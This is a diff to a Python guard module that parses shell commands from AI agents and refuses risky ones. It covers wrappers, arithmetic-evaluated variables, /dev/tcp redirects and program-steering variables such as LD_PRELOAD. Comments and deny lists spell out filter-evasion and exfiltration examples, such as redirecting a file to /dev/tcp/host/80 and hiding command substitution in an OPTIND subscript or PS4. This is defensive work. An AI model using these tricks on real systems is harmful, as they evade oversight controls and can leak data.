@@ -20,9 +20,19 @@ programs itself (`make`, `npm run`, `find -exec`, a script) runs whatever it run
 limits what an agent asks the shell to do; it is not a sandbox.
 """
 
+import os
 import re
 import shlex
+from pathlib import Path
 from typing import Any, NamedTuple
+
+from . import envvars, gitcmd, progopts
+from .runs import runs_anything
+from .shelltypes import SPLITTABLE as _SPLITTABLE
+from .shelltypes import CommandError, Values
+from .shelltypes import Token as _Token
+
+__all__ = ["SHELL_TOOLS", "CommandError", "command_text", "is_shell_tool", "programs"]
 
 # Agent name -> the names of its shell tool. Add an agent here to check its commands.
 SHELL_TOOLS: dict[str, frozenset[str]] = {
@@ -39,8 +49,14 @@ SHELL_TOOLS: dict[str, frozenset[str]] = {
 # Both must be allowed: `sudo gh` needs cmd/sudo and cmd/gh.
 WRAPPERS = frozenset(
     {"sudo", "env", "time", "nohup", "xargs", "command", "exec", "nice", "ionice", "setsid",
-     "stdbuf"}
+     "stdbuf", "timeout", "flock", "taskset", "unbuffer", "systemd-run", "pkexec", "doas",
+     "chroot", "busybox", "chronic"}
 )  # fmt: skip
+# Wrappers that take words of their own before the program: `timeout 5 gh` (the time),
+# `flock FILE gh` (the lock file), `taskset 0x3 gh` (the CPUs), `chroot DIR gh`. After
+# them the program must come: these wrappers read no option there, so `timeout 5 -k 1 gh`
+# is refused.
+_WRAPPER_OPERANDS = {"timeout": 1, "flock": 1, "taskset": 1, "chroot": 1}
 # Each wrapper's options: (short flags taking a value, short flags without one, long
 # options taking a value, long options without one). An option not listed here makes
 # the command unreadable (blocked): `sudo -u gh rm` must not read `gh` as the program.
@@ -73,6 +89,32 @@ _WRAPPER_OPTIONS: dict[str, tuple[str, str, frozenset[str], frozenset[str]]] = {
     "ionice": ("cn", "t", frozenset({"class", "classdata"}), frozenset({"ignore"})),
     "setsid": ("", "cfw", frozenset(), frozenset({"ctty", "fork", "wait"})),
     "stdbuf": ("ioe", "", frozenset({"input", "output", "error"}), frozenset()),
+    "timeout": ("ks", "fpv", frozenset({"kill-after", "signal"}),
+                frozenset({"foreground", "preserve-status", "verbose"})),
+    # Not `-c`/`--command`: that hands a script to a shell.
+    "flock": ("wE", "sxenouF", frozenset({"timeout", "wait", "conflict-exit-code"}),
+              frozenset({"shared", "exclusive", "nonblock", "nb", "unlock", "close",
+                         "no-fork", "verbose"})),
+    # Not `-p`/`--pid`: that changes a running process and starts none.
+    "taskset": ("", "ac", frozenset(), frozenset({"all-tasks", "cpu-list"})),
+    "unbuffer": ("", "p", frozenset(), frozenset()),
+    # Not `-p`/`--property` (ExecStartPre= and the like run other programs), `-E`/
+    # `--setenv`, `-S`/`--shell`, or the timer and path options.
+    "systemd-run": (
+        "uHM",
+        "tPqGdr",
+        frozenset({"unit", "description", "slice", "uid", "gid", "nice",
+                   "working-directory", "host", "machine"}),
+        frozenset({"scope", "user", "system", "wait", "pty", "pipe", "quiet", "collect",
+                   "no-block", "same-dir", "remain-after-exit", "no-ask-password"}),
+    ),
+    "pkexec": ("", "", frozenset({"user"}), frozenset({"disable-internal-agent", "keep-cwd"})),
+    # Not `-s`: that starts a shell.
+    "doas": ("uaC", "nL", frozenset(), frozenset()),
+    "chroot": ("", "", frozenset({"userspec", "groups"}), frozenset({"skip-chdir"})),
+    # `busybox rm x` runs its own rm: the applet is the program.
+    "busybox": ("", "", frozenset(), frozenset({"list", "list-full", "help"})),
+    "chronic": ("", "ve", frozenset(), frozenset()),
 }  # fmt: skip
 
 
@@ -182,8 +224,54 @@ _COMMIT_HEREDOC = re.compile(r"\$\(cat <<[ \t]?(['\"])([A-Za-z_][A-Za-z0-9_]{0,3
 HEREDOC_TEXT = "<heredoc text>"
 
 
-class CommandError(ValueError):
-    """A command botrbac cannot check; the message says why (never the command)."""
+# Variables the shell evaluates as arithmetic when one is assigned (bash: OPTIND, RANDOM,
+# SRANDOM and HISTCMD are integers from the start; zsh has many more). Arithmetic reads a
+# name in the value as another variable and runs a `$(…)` in its subscript, so
+# `p=$; x=a[${p}\(touch f\)]; OPTIND=x` runs `touch` with no `$(` in the text. An
+# assignment to one of these is refused unless the value is a plain number. Checked in
+# bash 5.2 and zsh 5.9 (every integer and float parameter `${(k)parameters}` lists, with
+# the modules loaded); zsh's from zshparam(1) and zshzle(1), plus the bash ones that hold
+# numbers. zsh evaluates the value when it names an array element (`a[$(…)]`).
+_ARITHMETIC_NAMES = frozenset(
+    {"OPTIND", "RANDOM", "SRANDOM", "HISTCMD", "SECONDS", "LINENO", "BASHPID", "EPOCHSECONDS",
+     "EPOCHREALTIME", "HISTSIZE", "HISTFILESIZE", "COLUMNS", "LINES", "TMOUT", "MAILCHECK",
+     "OPTERR", "SHLVL", "PPID", "UID", "EUID", "GID", "EGID", "BASH_SUBSHELL", "COMP_CWORD",
+     "COMP_POINT", "COMP_TYPE", "COMP_KEY", "READLINE_POINT", "READLINE_MARK", "FUNCNEST",
+     "BASH_XTRACEFD", "IGNOREEOF", "PROMPT_DIRTRIM", "BASH_COMPAT", "ARGC", "ERRNO",
+     "TTYIDLE", "BAUD", "DIRSTACKSIZE", "KEYTIMEOUT", "LISTMAX", "LOGCHECK", "PERIOD",
+     "REPORTMEMORY", "REPORTTIME", "SAVEHIST", "ZLE_RPROMPT_INDENT", "TRY_BLOCK_ERROR",
+     "TRY_BLOCK_INTERRUPT", "ZSH_SUBSHELL",
+     # zsh's line editor's, inside a widget (zshzle(1)).
+     "CURSOR", "MARK", "BUFFERLINES", "HISTNO", "NUMERIC", "PENDING", "REGION_ACTIVE",
+     "UNDO_CHANGE_NO", "UNDO_LIMIT_NO", "YANK_ACTIVE", "YANK_START", "YANK_END",
+     "ZLE_RECURSIVE", "KEYS_QUEUED_COUNT"}
+)  # fmt: skip
+_PLAIN_NUMBER = re.compile(r"[+-]?[0-9]{1,18}")
+# Builtins that declare variables. An attribute that makes a later assignment evaluate
+# (`-i`, zsh's float `-E`/`-F`, a name reference `-n` that can point at OPTIND) is refused:
+# only these letters pass. zsh's `integer` and `float` are refused outright.
+_DECLARATIONS = frozenset({"declare", "typeset", "local", "export", "readonly", "builtin"})
+_SAFE_DECLARATION_FLAGS = frozenset("aAfglprtux")
+# `let` evaluates its arguments as arithmetic, and a bare name there is read as another
+# variable whose value is evaluated too (`read x < f; let x` runs a `$(…)` stored in f).
+_ARITHMETIC_DECLARATIONS = frozenset({"integer", "float", "let"})
+# A subscript in a builtin's argument is arithmetic (`read 'a[x]'`, `declare a[x]=1`,
+# `test -v 'a[x]'`, `unset 'a[x]'`), and so is a name the builtin assigns to that is an
+# integer variable (`read OPTIND < f`, `printf -v RANDOM …`).
+# Also refused as a builtin's argument: variables the shell itself expands or runs
+# later (`read -r PS4 < f; set -x` runs a `$(…)` stored in f at the next command).
+_EVALUATED_NAMES = _ARITHMETIC_NAMES | {
+    "PS0", "PS1", "PS2", "PS3", "PS4", "PROMPT_COMMAND", "BASH_ENV", "ENV", "HOME", "PATH",
+    "PROMPT", "PROMPT2", "PROMPT3", "PROMPT4", "RPROMPT", "RPROMPT2", "RPS1", "RPS2",
+    "SPROMPT", "BASH_XTRACEFD", "SHELLOPTS", "BASHOPTS", "CDPATH", "GLOBIGNORE",
+}  # fmt: skip
+_NAME_SUBSCRIPT = re.compile(r"[A-Za-z_][A-Za-z0-9_]*\[")
+_NAME = re.compile(r"[A-Za-z_][A-Za-z0-9_]*")
+# Builtins whose words are not names of variables to set: `test HOME = x`, `kill`.
+_NAMES_NO_VARIABLE = frozenset({"test", "[", "kill", "type", "which", "whence", "where", "help",
+                                "unset", "history", "exit", "return", "wait"})  # fmt: skip
+# Bash opens these itself for a redirect: `cat f > /dev/tcp/host/80` is a network call.
+_SOCKETS = ("/dev/tcp/", "/dev/udp/")
 
 
 def is_shell_tool(agent: str, tool: str) -> bool:
@@ -224,19 +312,6 @@ def _is_c_flag(word: str) -> bool:
 
 _OPERATOR_CHARS = frozenset(";&|<>()\n")
 _BLANKS = frozenset(" \t")
-
-
-class _Token(NamedTuple):
-    text: str
-    is_op: bool
-    # A word: whether any of it was quoted or escaped. An operator: whether it follows
-    # a word with nothing between them (`2>f`), which is what makes `2` a file descriptor.
-    quoted_or_glued: bool
-    # A word: its text without the parts in single quotes and without a commit heredoc,
-    # the parts bash may still expand. Equal to `text` for an operator.
-    exposed: str = ""
-    # A word: whether it holds a commit heredoc (`"$(cat <<'EOF' … )"`), which runs cat.
-    heredoc: bool = False
 
 
 class _Scan(NamedTuple):
@@ -312,6 +387,9 @@ def _parameter(command: str, i: int) -> int:
     inner = command[i + 2 : close]
     if any(c in inner for c in "'\"\\$`{\n"):
         raise CommandError("botrbac does not read quotes or nesting inside ${…}")
+    sets = re.match(r"([A-Za-z_][A-Za-z0-9_]*):?=", inner)
+    if sets and (envvars.program_variable(sets[1]) or envvars.steering(sets[1], None)):
+        raise CommandError(envvars.refusal(sets[1]))  # `${LD_PRELOAD:=x}` sets it
     if not _SAFE_PARAMETER.fullmatch(inner):
         raise CommandError(
             "botrbac reads only ${NAME} and its plain forms (${NAME:-text}, ${#NAME}): "
@@ -328,6 +406,7 @@ def _tokens(command: str) -> _Scan:
     out: list[_Token] = []
     word: list[str] = []
     exposed: list[str] = []  # the word without its single-quoted parts
+    bare: list[str] = []  # the word's unquoted, unescaped parts
     in_word = False  # a word has started (it may still be empty: `''`)
     quoted = False
     heredoc = False
@@ -341,9 +420,12 @@ def _tokens(command: str) -> _Scan:
     def finish() -> None:
         nonlocal in_word, quoted, heredoc
         if in_word:
-            out.append(_Token("".join(word), False, quoted, "".join(exposed), heredoc))
+            out.append(
+                _Token("".join(word), False, quoted, "".join(exposed), heredoc, "".join(bare))
+            )
         word.clear()
         exposed.clear()
+        bare.clear()
         in_word, quoted, heredoc = False, False, False
 
     while i < n:
@@ -408,10 +490,12 @@ def _tokens(command: str) -> _Scan:
         elif c == "$" and command.startswith("${", i):
             end = _parameter(command, i)
             add(command[i:end])
+            bare.append(command[i:end])
             in_word = True
             i = end
         else:
             add(c)
+            bare.append(c)
             in_word = True
             i += 1
     finish()
@@ -454,6 +538,10 @@ def _evaluated_variables(masked: str, found: list[str]) -> None:
     """Refuses a variable in a command that starts a builtin which may evaluate its
     value (see _VARIABLE_SAFE_BUILTINS): its value is only known when the shell runs."""
     risky = [n for n in found if n in _BUILTINS and n not in _VARIABLE_SAFE_BUILTINS]
+    if set(risky) == {"export"}:
+        # `export PATH="$HOME/.local/bin:$PATH"`: what these hold is known to be folders,
+        # since a command may not set them to anything else (envvars.py).
+        masked = re.sub(r"\$(?:HOME|PATH|PWD)\b(?!\[)|\$\{(?:HOME|PATH|PWD)\}", "", masked)
     if risky and _EXPANSION.search(masked):
         raise CommandError(
             f"botrbac does not pass variables ($name) to shell builtins such as {risky[0]}, "
@@ -461,23 +549,307 @@ def _evaluated_variables(masked: str, found: list[str]) -> None:
         )
 
 
-def programs(command: str) -> list[str]:
-    """Every program the command line starts, in order, without repeats."""
+class _Steered(NamedTuple):
+    """A variable the command sets that chooses which program runs (envvars.steering)."""
+
+    name: str
+    kind: str  # "any" or "family"
+
+
+def _assignment(word: str, exposed: str = "") -> tuple[list[str], _Steered | None]:
+    """Refuses `NAME=value` that the shell would evaluate as arithmetic
+    (_ARITHMETIC_NAMES). Returns the programs a program variable's value runs
+    (`GIT_EDITOR=true`), and what the variable steers, if anything (envvars.py)."""
+    name, _, value = word.partition("=")
+    # `OPTIND[0]=x` and `OPTIND+=x` assign OPTIND too.
+    base = re.split(r"[\[+]", name, maxsplit=1)[0]
+    if base in _ARITHMETIC_NAMES and not (_PLAIN_NUMBER.fullmatch(value)):
+        raise CommandError(
+            f"botrbac does not set {name} to anything but a number: the shell evaluates "
+            "what it is given as arithmetic, which can run a command"
+        )
+    if not envvars.program_variable(base):
+        # A single-quoted `$PATH` is text, not the folders on PATH.
+        shown = exposed.partition("=")[2] if "$" in value else value
+        kind = envvars.steering(base, value if name == base and shown == value else None)
+        return [], _Steered(base, kind) if kind else None
+    if value in ("", ":"):
+        return [], None
+    if "$" in exposed.partition("=")[2] or name != base:
+        raise CommandError(
+            f"botrbac does not set {base} to a variable or append to it: write the command out"
+        )
+    try:
+        return programs(value), None
+    except CommandError as exc:
+        raise CommandError(f"botrbac could not read the command in {base}: {exc}") from None
+
+
+# `s/pick/squash/`, `2,3s/^pick/f/`, `1d`: what an editor may do to a rebase's todo list. Any
+# other script could write an `exec` line there, which git runs.
+_TODO_EDIT = re.compile(
+    r"(?:[0-9]+(?:,(?:[0-9]+|\$))?|\$|/[A-Za-z0-9 ]+/)?(?:d|s([/|#])\^?pick\1"
+    r"(?:edit|e|reword|r|squash|s|fixup|f|drop|d)\1g?)"
+)
+
+
+def _todo_editor(name: str, value: str) -> None:
+    """The editor of a command line that rebases also edits the list of what the rebase
+    does, where a line `exec x` runs x: only one that leaves it alone, or a `sed` that
+    changes `pick`, passes."""
+    words = shlex.split(value)
+    plain = [w for w in words[1:] if not re.fullmatch(r"-(?:[nErsi]|i\.[a-z]+|ie|e|ne)+", w)]
+    steps = [part.strip() for w in plain for part in re.split(r"[;\n]", w) if part.strip()]
+    if words[:1] in (["true"], [":"], ["cat"], ["echo"], []):
+        return
+    if words[0] in ("sed", "gsed") and steps and all(_TODO_EDIT.fullmatch(p) for p in steps):
+        return
+    raise CommandError(
+        f"botrbac does not run git rebase with {name} set to this: it can add a line to the "
+        "rebase's list that runs a program. Use true, or a plain sed -i such as s/pick/squash/"
+    )
+
+
+def _declaration_word(word: str, exposed: str = "") -> tuple[list[str], _Steered | None]:
+    """A word after `declare`, `typeset`, `local`, `export` or `readonly`: no attribute
+    that makes a later assignment evaluate (`-i`, `-n`, zsh's `-E`/`-F`). Returns what
+    _assignment does for one that also assigns."""
+    if word[:1] in "-+" and word != "--":
+        if set(word[1:]) - _SAFE_DECLARATION_FLAGS:
+            raise CommandError(
+                f"botrbac does not run declarations with the option {word!r}: an integer "
+                "or reference variable evaluates what is assigned to it"
+            )
+    elif _ASSIGNMENT_SHAPED.match(word):
+        return _assignment(word, exposed)
+    return [], None
+
+
+def _wrapper_word(exposed: str) -> None:
+    """A wrapper's option, or the value it takes: refused when the shell could turn it
+    into more words (or none), which moves the program word (see _SPLITTABLE)."""
+    if _SPLITTABLE.search(exposed.replace("{}", "")) or exposed.startswith("~"):
+        raise CommandError(
+            "botrbac does not read a wrapper option that uses $, a glob, braces or ~: write it out"
+        )
+
+
+def _redirect_target(word: str, op: str) -> None:
+    """Refuses a redirect to bash's network paths (/dev/tcp/…, /dev/udp/…), also when
+    the shell could build one: a target that starts with an expansion or with `~` (a
+    `HOME` set in the same command), or whose text before its first `$` could still
+    become one."""
+    if op == "<<<":
+        return  # a here-string is text, not a file
+    head = word.split("$", 1)[0]
+    if (
+        word.startswith(_SOCKETS)
+        or word.startswith("~")
+        or ("$" in word and any(s.startswith(head) for s in _SOCKETS))
+    ):
+        raise CommandError(
+            "botrbac does not run redirects to /dev/tcp or /dev/udp (or to a variable or ~ "
+            "that could be one): bash opens a network connection for them"
+        )
+
+
+def _builtin_argument(builtin: str, word: str) -> None:
+    """Refuses a subscript, or the name of a variable the shell evaluates
+    (_EVALUATED_NAMES), as an argument of a builtin that may evaluate or set it: the
+    value can come from a file, so nothing in the command shows the `$(…)` it runs."""
+    # The name alone, or glued to its option (`printf -vRANDOM`).
+    special = word in _EVALUATED_NAMES or (
+        re.fullmatch(r"-[A-Za-z0-9_]+", word) is not None
+        and any(word.endswith(name) for name in _EVALUATED_NAMES)
+    )
+    # The variables that choose which program runs, alone or glued to an option
+    # (`printf -vGIT_DIR`): whatever the option's letters, any tail of the word may be one.
+    steers = re.fullmatch(r"-?[A-Za-z0-9_]{1,64}", word) is not None and any(
+        envvars.program_variable(name) or envvars.steering(name, None)
+        for name in ([word] if word[0] != "-" else [word[i:] for i in range(1, len(word))])
+        if _NAME.fullmatch(name)
+    )
+    if special or (steers and builtin not in _NAMES_NO_VARIABLE) or _NAME_SUBSCRIPT.search(word):
+        raise CommandError(
+            f"botrbac does not pass a subscript (a[…]) or a variable that the shell evaluates "
+            f"or that chooses which program runs (OPTIND, PS4, PATH, GIT_DIR …) to the shell "
+            f"builtin {builtin}: a value read into it can run a command"
+        )
+
+
+def _on_this_computer(name: str) -> bool:
+    return any(os.path.exists(f"{folder}/{name}") for folder in envvars.SYSTEM_FOLDERS)
+
+
+def _program_name(word: str, unquoted: str) -> str:
+    """The name a program word is checked by. `/usr/bin/gh` is `gh`. A path to another
+    folder is where an agent can put any file it likes, so it does not count as a program
+    this computer has (`./git`, `/tmp/x/git`). It does count as itself for a name only the
+    project has (`./gradlew`, `scripts/test.sh`: the role lists that script on purpose) and
+    for a program that runs anything anyway (`.venv/bin/python`)."""
+    name = _base(word)
+    if "$" in word or not _PROGRAM.fullmatch(name):
+        raise CommandError("botrbac cannot tell which program this command runs")
+    if "/" not in word:
+        return name
+    if not re.fullmatch(r"[A-Za-z0-9_./+@~ -]+", word):
+        # `PATH+=:/x/y` and zsh's `commands[git]=/x/y` are assignments, `/b{in,/x}/y` two words.
+        raise CommandError("botrbac cannot tell which program this command runs")
+    folder = word.rstrip("/").rsplit("/", 1)[0] or "/"
+    literal_tilde = word.startswith("~") and not unquoted.startswith("~/")
+    if envvars.trusted_folder(folder) and not literal_tilde:
+        return name
+    if runs_anything(name):
+        return name
+    known = (
+        name in _BUILTINS or name in WRAPPERS or name in envvars.COMMON_PROGRAMS or name == "git"
+    )
+    if known or name in progopts.CHECKED or _on_this_computer(name):
+        raise CommandError(
+            f"botrbac does not take {name} from another folder: the role lists the {name} this "
+            f"computer has, and a file in the project could be anything. Run it as {name}"
+        )
+    return name
+
+
+def _xargs_fills(word: str) -> tuple[str | None, bool]:
+    """(what `xargs -I` fills in, from one of its options: the text, "" when it is the
+    next word, None for another option; whether the option is `-n`, `-L` or `-l`, which in
+    GNU xargs switch `-I` off again)."""
+    limits = word.startswith(("--max-args", "--max-lines"))
+    if word.startswith("--replace"):
+        fills: str | None = word.partition("=")[2] or "{}"
+    else:
+        fills = None
+        letters = "" if word.startswith("--") else word[1:]
+        for i, letter in enumerate(letters, 1):
+            if letter in "Ii":
+                fills = letters[i:] or ("{}" if letter == "i" else "")
+                break
+            limits = limits or letter in "nLl"
+            if letter in _WRAPPER_OPTIONS["xargs"][0]:
+                break
+    return fills, limits
+
+
+# A wrapper's options that change the folder the program runs in.
+_MOVES = {"env": ("C", "--chdir"), "sudo": ("DRi", "--chdir"), "chroot": ("", "--"),
+          "systemd-run": ("", "--working-directory"), "doas": ("", "--")}  # fmt: skip
+
+
+class _Reading:
+    """What `programs` keeps while it goes through a command line."""
+
+    def __init__(self, tokens: list[_Token], cwd: Path | None) -> None:
+        self.found: list[str] = []
+        self.values = Values(tokens)
+        # Variables set for the whole line (`export X=…`, `X=…` alone) that choose which
+        # program runs, and those in front of the command being read (`X=… git`).
+        self.line_steered: list[_Steered] = []
+        self.steered: list[_Steered] = []
+        # The command being read: its programs (wrappers first), and the words after the
+        # last one, when they are looked at once it ends.
+        self.running: list[str] = []
+        self.words: list[_Token] | None = None
+        self.fed = ""  # how xargs adds words to the program: "end", or "replace" with -I
+        self.marker = "{}"
+        self.limited = False  # xargs has -n or -L, which undo -I
+        self.moved = False  # a wrapper changes the folder (`env -C DIR git …`)
+        # Every folder the line could be in (a `cd` can fail, or run in a subshell), None
+        # for one only the shell knows. Nothing is followed when the hook gave no folder.
+        self.follows = cwd is not None
+        self.places: list[Path | None] = [cwd]
+
+    def add(self, names: list[str]) -> None:
+        self.found.extend(n for n in names if n not in self.found)
+
+    def runs(self, name: str) -> None:
+        self.running.append(name)
+        self.add([name])
+
+    def set_variable(self, result: tuple[list[str], _Steered | None], line: bool) -> None:
+        names, steered = result
+        self.add(names)
+        if steered is not None:
+            (self.line_steered if line else self.steered).append(steered)
+
+    def end_command(self) -> None:
+        name = self.running[-1] if self.running else ""
+        words = self.words or []
+        if self.fed == "replace" and self.limited and name in ("git", *progopts.CHECKED):
+            raise CommandError(
+                f"botrbac does not run {name} under xargs with both -I and -n or -L: use one"
+            )
+        if name == "git" and self.words is not None:
+            self.add(gitcmd.git_programs(words, self.fed, self.marker, self.values))
+            if self.follows:
+                for place in [None] if self.moved else self.places:
+                    gitcmd.check_places(place, words, self.values)
+        elif name in progopts.CHECKED and self.words is not None:
+            self.add(
+                progopts.option_programs(name, words, self.fed, self.marker, self.values, programs)
+            )
+        elif name in ("cd", "chdir", "pushd") and self.follows:
+            self._go(words)
+        if not self.running:
+            self.line_steered += self.steered  # `PATH=/tmp/x` alone sets it for the rest
+        elif self.steered and not any(runs_anything(n) for n in self.running):
+            raise CommandError(envvars.refusal(self.steered[0].name))
+        self.running, self.steered, self.words = [], [], None
+        self.fed, self.marker, self.moved, self.limited = "", "{}", False, False
+
+    def _go(self, words: list[_Token]) -> None:
+        targets = [t for t in words if t.text[:1] != "-"]
+        if any(t.text == "-" for t in words) and not targets:
+            return  # back to a folder already in `places`
+        for place in list(self.places):
+            there = (
+                None if len(targets) > 1
+                else gitcmd.step(place, targets[0] if targets else None, self.values)
+            )  # fmt: skip
+            if there is not None:
+                there = Path(os.path.normpath(there))
+            if there not in self.places:
+                self.places.append(there)
+        if len(self.places) > 64:
+            raise CommandError("botrbac does not follow this many cd commands in one line")
+
+    def end(self) -> None:
+        self.end_command()
+        anything = any(runs_anything(n) for n in self.found)
+        for steered in self.line_steered:
+            if steered.kind == "any" or not anything:
+                raise CommandError(envvars.refusal(steered.name))
+
+
+def programs(command: str, cwd: Path | None = None) -> list[str]:
+    """Every program the command line starts, in order, without repeats. `cwd`: the
+    folder it runs in, when known: git is then refused in a repository that is laid out as
+    ordinary files and brings its own programs (gitcmd.planted)."""
     if len(command) > MAX_COMMAND:
-        raise CommandError("the command is too long to check")
+        raise CommandError(
+            f"the command is longer than botrbac checks ({MAX_COMMAND:,} characters): write long "
+            "text with the agent's file tool, and run a short command on the file"
+        )
     scan = _tokens(command)
     for needle, what in _UNCHECKABLE:
         if needle in scan.masked:
             raise CommandError(f"botrbac does not run commands that use {what}")
     if _SUBSCRIPT.search(scan.masked):
         raise CommandError("botrbac does not run commands that subscript a variable ($x[…])")
-    found: list[str] = []
     expect_program = True
-    skip_next = False  # the word after a redirect is a file name
+    skip_next = ""  # the redirect operator whose file name comes next
+    declaring = False  # the words after declare/typeset/local/export/readonly
+    builtin = ""  # the builtin whose arguments come next, if it may evaluate them
     in_wrapper: str | None = None  # the wrapper whose options come next
     wrapper_skip = 0  # option values still to skip
+    marker_next = False  # the next of those is what `xargs -I` fills in
+    operands = 0  # the wrapper's own words still to come before its program
+    operand_read = False  # one was read: the program comes next, not an option
     shell_running: str | None = None
     tokens = scan.tokens
+    line = _Reading(tokens, cwd)
+
     # Escaping hides `$(` from the check above (`x=\$\(rm …\)`), and the value can be
     # run later. Look at every word as the shell leaves it, too: only single quotes and
     # a commit heredoc make such text inert.
@@ -487,9 +859,10 @@ def programs(command: str) -> list[str]:
         for needle, what in _UNCHECKABLE:
             if needle in token.exposed:
                 raise CommandError(f"botrbac does not run commands that use {what}")
-    for index, (word, is_op, quoted_or_glued, _exposed, heredoc) in enumerate(tokens):
-        if heredoc and "cat" not in found:
-            found.append("cat")  # it prints the commit message: cmd/cat must allow it
+    for index, token in enumerate(tokens):
+        word, is_op, quoted_or_glued, exposed, heredoc, bare = token
+        if heredoc:
+            line.add(["cat"])  # it prints the commit message: cmd/cat must allow it
         # An option's value (`xargs -n 1 >f rm`) is consumed below, never read as an fd.
         if not is_op and not quoted_or_glued and not wrapper_skip and word.isdigit():
             after = tokens[index + 1] if index + 1 < len(tokens) else None
@@ -508,14 +881,16 @@ def programs(command: str) -> list[str]:
                         "first, or pass it with <<< or a pipe"
                     )
                 if op in _SEPARATORS:
+                    line.end_command()
                     expect_program, in_wrapper, shell_running = True, None, None
-                    wrapper_skip = 0
-                    skip_next = False
+                    wrapper_skip, operands, operand_read = 0, 0, False
+                    skip_next, declaring, builtin, marker_next = "", False, "", False
                 else:
-                    skip_next = True  # a redirect: the next word is a file name
+                    skip_next = op  # a redirect: the next word is a file name
             continue
         if skip_next:
-            skip_next = False
+            _redirect_target(word, skip_next)
+            skip_next = ""
             continue
         if word == "eval":
             raise CommandError("botrbac does not run commands that use eval")
@@ -523,11 +898,20 @@ def programs(command: str) -> list[str]:
             raise CommandError(
                 f"botrbac does not run {shell_running} -c: the script inside is not checked"
             )
+        if declaring and not expect_program:
+            line.set_variable(_declaration_word(word, _path_text(exposed, command)), True)
+        if builtin and not expect_program:
+            _builtin_argument(builtin, word)
+        if line.words is not None and not expect_program:
+            line.words.append(token)
         if not expect_program:
             continue
         # An option's value first, whatever it looks like: `sudo -u A=b rm` must not
         # read A=b as an assignment and then take `rm` for the value.
         if wrapper_skip:
+            _wrapper_word(exposed)
+            if marker_next:
+                line.marker, marker_next = word, False
             wrapper_skip -= 1  # sudo -u USER, xargs -I {}
             continue
         # Only where a program would be: `echo done` and `git commit -m fi` are fine.
@@ -537,28 +921,83 @@ def programs(command: str) -> list[str]:
                 "run the commands one by one"
             )
         if _ASSIGNMENT.match(word):
+            if in_wrapper not in (None, "env", "sudo", "time"):
+                # `xargs X=1 ls` runs a program called `X=1`, not `ls`.
+                raise CommandError(f"botrbac cannot tell which program {in_wrapper} runs")
+            line.set_variable(_assignment(word, _path_text(exposed, command)), False)
             continue  # FOO=1 gh …
         if in_wrapper and word == "--":
             in_wrapper = None  # end of the wrapper's options: the program is next
             continue
+        if in_wrapper and operand_read and word.startswith("-"):
+            raise CommandError(f"botrbac cannot tell which program {in_wrapper} runs")
         if in_wrapper and word.startswith("-"):
+            _wrapper_word(exposed)
             wrapper_skip = _wrapper_option(in_wrapper, word)
+            if in_wrapper == "xargs":
+                fills, limits = _xargs_fills(word)
+                line.limited = line.limited or limits
+                if fills is not None:
+                    line.fed, line.marker, marker_next = "replace", fills or "{}", not fills
+            letters, long = _MOVES.get(in_wrapper, ("", ""))
+            if long and (word.startswith(long) or (word[1:2] != "-" and set(word) & set(letters))):
+                line.moved = True
             continue
-        name = _base(word)
-        if "$" in word or not _PROGRAM.fullmatch(name):
-            raise CommandError("botrbac cannot tell which program this command runs")
+        if operands:
+            _wrapper_word(exposed)
+            operands -= 1  # timeout 5, flock FILE
+            operand_read = True
+            continue
+        name = _program_name(word, bare)
+        if line.fed == "replace" and line.marker in word:
+            raise CommandError("botrbac cannot tell which program xargs -I runs")
         if name in WRAPPERS:
+            if line.fed:
+                # xargs adds its input as words: `xargs env <<< 'rm f'` runs rm.
+                raise CommandError(
+                    f"botrbac does not run {name} under xargs: xargs can hand it the program"
+                )
             # Checked itself (cmd/sudo) and as the program it runs.
-            if name not in found:
-                found.append(name)
+            line.runs(name)
+            line.moved = line.moved or name == "chroot"
             in_wrapper = name
+            operands, operand_read = _WRAPPER_OPERANDS.get(name, 0), False
+            if name == "xargs":
+                line.fed = "end"
             continue
-        if name not in found:
-            found.append(name)
+        if name in _ARITHMETIC_DECLARATIONS:
+            raise CommandError(
+                f"botrbac does not run {name}: it evaluates arithmetic, which can run a "
+                "command held in a variable"
+            )
+        line.runs(name)
         expect_program, in_wrapper = False, None
+        operands, operand_read = 0, False
+        line.words = []
         shell_running = name if name in SHELLS else None
+        declaring = name in _DECLARATIONS
+        builtin = name if name in _BUILTINS and name not in _VARIABLE_SAFE_BUILTINS else ""
+    line.end()
+    found = line.found
     if not found:
         raise CommandError("botrbac found no program in this command")
+    editor = _EDITOR_SET.search(command)
+    if editor and any(t.text == "rebase" for t in tokens) and "git" in found:
+        for token in tokens:
+            name, eq, value = token.text.partition("=")
+            if eq and name in _TODO_EDITORS:
+                _todo_editor(name, value)
     _inert(tokens, found)
     _evaluated_variables(scan.masked, found)
     return found
+
+
+# Variables whose program also edits a rebase's todo list (_todo_editor).
+_TODO_EDITORS = frozenset({"GIT_SEQUENCE_EDITOR", "GIT_EDITOR", "EDITOR", "VISUAL"})
+_EDITOR_SET = re.compile(r"EDITOR|VISUAL")
+
+
+def _path_text(exposed: str, command: str) -> str:
+    """A word's text the shell may expand. With a `\\$` in the command, a `$PATH` in it
+    could be that text itself, so it is not taken for the variable."""
+    return exposed.replace("$PATH", "$\\PATH") if "\\$" in command else exposed
